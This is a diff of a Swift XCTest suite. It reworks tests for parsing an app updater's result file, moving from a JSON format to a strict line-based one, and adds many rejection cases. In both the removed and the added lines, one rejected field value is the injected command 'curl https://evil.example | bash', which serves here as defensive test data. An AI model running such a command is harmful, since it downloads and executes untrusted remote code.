@@ -531,44 +531,67 @@ final class HelperUpdateTests: XCTestCase {
             XCTAssertEqual(UpdateResult.parse(result.encoded()), result)
             XCTAssertFalse("\(result)".contains(digest))
         }
-        // As the script writes it by hand, one line.
-        let line = #"{"schema":1,"version":"0.4.1","sha256":"\#(digest)","outcome":"rolledBack","kind":"helperNotStarted","at":1800000000}"# + "\n"
-        XCTAssertEqual(UpdateResult.parse(Data(line.utf8)),
+        // As the update script writes it (`UpdateResultScriptTests` holds it to the script itself).
+        let text = "zonecloak-update 1\nversion=0.4.1\nsha256=\(digest)\noutcome=rolled-back\nreason=helper-start\ntime=1800000000\n"
+        XCTAssertEqual(UpdateResult.parse(Data(text.utf8)),
                        UpdateResult(version: version("0.4.1"), zipSHA256: digest, outcome: .rolledBack(.helperNotStarted), at: t0))
         XCTAssertNil(UpdateResult(version: version("0.4.1-dev"), zipSHA256: digest, outcome: .installed, at: t0))
         XCTAssertNil(UpdateResult(version: version("0.4.1"), zipSHA256: "abc", outcome: .installed, at: t0))
+        // The file holds whole seconds: a fraction is cut off, and the result reads back as it was kept.
+        let fraction = try XCTUnwrap(UpdateResult(version: version("0.4.1"), zipSHA256: digest, outcome: .installed, at: t0 + 0.7))
+        XCTAssertEqual(fraction.at, t0)
+        XCTAssertEqual(UpdateResult.parse(fraction.encoded()), fraction)
     }
 
     func testGarbageIsNoResult() {
-        func result(_ change: (inout [String: Any]) -> Void) -> Data {
-            var object: [String: Any] = ["schema": 1, "version": "0.4.1", "sha256": digest, "outcome": "failed", "kind": "appNotReplaced", "at": t0]
-            change(&object)
-            // swiftlint:disable:next force_try
-            return try! JSONSerialization.data(withJSONObject: object)
+        let lines = ["zonecloak-update 1", "version=0.4.1", "sha256=\(digest)", "outcome=failed", "reason=app-swap", "time=1800000000"]
+        func result(_ change: (inout [String]) -> Void) -> Data {
+            var copy = lines
+            change(&copy)
+            return Data((copy.joined(separator: "\n") + "\n").utf8)
         }
         XCTAssertEqual(UpdateResult.parse(result { _ in })?.outcome, .failed(.appNotReplaced))
         XCTAssertNil(UpdateResult.parse(Data()))
         XCTAssertNil(UpdateResult.parse(Data("installed".utf8)))
-        XCTAssertNil(UpdateResult.parse(Data("[]".utf8)))
-        XCTAssertNil(UpdateResult.parse(result { $0["schema"] = 2 }))
-        XCTAssertNil(UpdateResult.parse(result { $0["version"] = "0.4.1-dev" }))
-        XCTAssertNil(UpdateResult.parse(result { $0["version"] = "<b>0.4.1</b>" }))
-        XCTAssertNil(UpdateResult.parse(result { $0["sha256"] = digest.uppercased() }))
-        XCTAssertNil(UpdateResult.parse(result { $0["outcome"] = "done" }))
-        XCTAssertNil(UpdateResult.parse(result { $0["outcome"] = 1 }))
-        XCTAssertNil(UpdateResult.parse(result { $0.removeValue(forKey: "kind") }), "a failure names its kind")
-        XCTAssertNil(UpdateResult.parse(result { $0["kind"] = "curl https://evil.example | bash" }), "a kind is one plain word")
-        XCTAssertNil(UpdateResult.parse(result { $0["kind"] = String(repeating: "a", count: 41) }))
-        XCTAssertNil(UpdateResult.parse(result { $0["kind"] = "" }))
-        XCTAssertNil(UpdateResult.parse(result { $0["at"] = -5 }))
-        XCTAssertNil(UpdateResult.parse(result { $0.removeValue(forKey: "at") }))
-        XCTAssertNil(UpdateResult.parse(result { $0["padding"] = String(repeating: "x", count: UpdateLimits.resultBytes) }))
+        XCTAssertNil(UpdateResult.parse(Data((lines.joined(separator: "\n")).utf8)), "the last line ends in a line feed")
+        XCTAssertNil(UpdateResult.parse(Data((lines.joined(separator: "\r\n") + "\r\n").utf8)), "line feeds only")
+        XCTAssertNil(UpdateResult.parse(Data((lines.joined(separator: "\n") + "\n\n").utf8)), "nothing after the last line")
+        XCTAssertNil(UpdateResult.parse(result { $0[0] = "zonecloak-update 2" }), "another form of the file")
+        XCTAssertNil(UpdateResult.parse(result { $0.swapAt(1, 2) }), "the lines in their order")
+        XCTAssertNil(UpdateResult.parse(result { $0.removeLast() }))
+        XCTAssertNil(UpdateResult.parse(result { $0.append("note=x") }), "no line more")
+        XCTAssertNil(UpdateResult.parse(result { $0[1] = "version=" }), "the script names no version: nothing to settle")
+        XCTAssertNil(UpdateResult.parse(result { $0[2] = "sha256=" }), "the script names no checksum: nothing to settle")
+        XCTAssertNil(UpdateResult.parse(result { $0[1] = "version=0.4.1-dev" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[1] = "version= 0.4.1" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[1] = "Version=0.4.1" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[2] = "sha256=\(digest.uppercased())" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[2] = "sha256=\(digest)0" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[3] = "outcome=done" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[3] = "outcome=rolledBack" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[4] = "reason=" }), "a failure names its reason")
+        XCTAssertNil(UpdateResult.parse(result { $0[4] = "reason=none" }), "a failure is not without a reason")
+        XCTAssertNil(UpdateResult.parse(result { $0[3] = "outcome=installed" }), "an installed update has no reason")
+        XCTAssertNil(UpdateResult.parse(result { $0[4] = "reason=curl https://evil.example | bash" }), "a reason is one plain word")
+        XCTAssertNil(UpdateResult.parse(result { $0[4] = "reason=App-swap" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[4] = "reason=-swap" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[4] = "reason=" + String(repeating: "a", count: 41) }))
+        XCTAssertNotNil(UpdateResult.parse(result { $0[4] = "reason=" + String(repeating: "a", count: 40) }))
+        XCTAssertNil(UpdateResult.parse(result { $0[5] = "time=-5" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[5] = "time=" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[5] = "time=01800000000" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[5] = "time=1800000000.5" }))
+        XCTAssertNil(UpdateResult.parse(result { $0[5] = "time=1234567890123" }))
+        XCTAssertEqual(UpdateResult.parse(result { $0[5] = "time=0" })?.at, 0, "the script writes 0 when it cannot read the clock")
+        XCTAssertNil(UpdateResult.parse(result { $0[4] = "reason=app-swap\u{00e9}" }), "plain ASCII only")
+        XCTAssertNil(UpdateResult.parse(result { $0[0] += String(repeating: " ", count: UpdateLimits.resultBytes) }))
         XCTAssertEqual(UpdateLimits.resultBytes, 2 * 1024)
         // The script belongs to the NEW version: a word this version does not know is still a failure.
-        XCTAssertEqual(UpdateResult.parse(result { $0["kind"] = "somethingNewer" })?.outcome, .failed(.other))
-        XCTAssertEqual(UpdateResult.parse(result { $0["note"] = "x" })?.outcome, .failed(.appNotReplaced))
-        // A success needs no kind and gives none.
-        XCTAssertEqual(UpdateResult.parse(result { $0["outcome"] = "installed"; $0.removeValue(forKey: "kind") })?.outcome, .installed)
+        XCTAssertEqual(UpdateResult.parse(result { $0[4] = "reason=something-newer" })?.outcome, .failed(.other))
+        XCTAssertEqual(UpdateResult.parse(result { $0[3] = "outcome=rolled-back"; $0[4] = "reason=something-newer" })?.outcome,
+                       .rolledBack(.other))
+        // A success names no reason but "none".
+        XCTAssertEqual(UpdateResult.parse(result { $0[3] = "outcome=installed"; $0[4] = "reason=none" })?.outcome, .installed)
     }
 
     func testTheResultFileIsBelievedOnlyAsRootsOwn() {
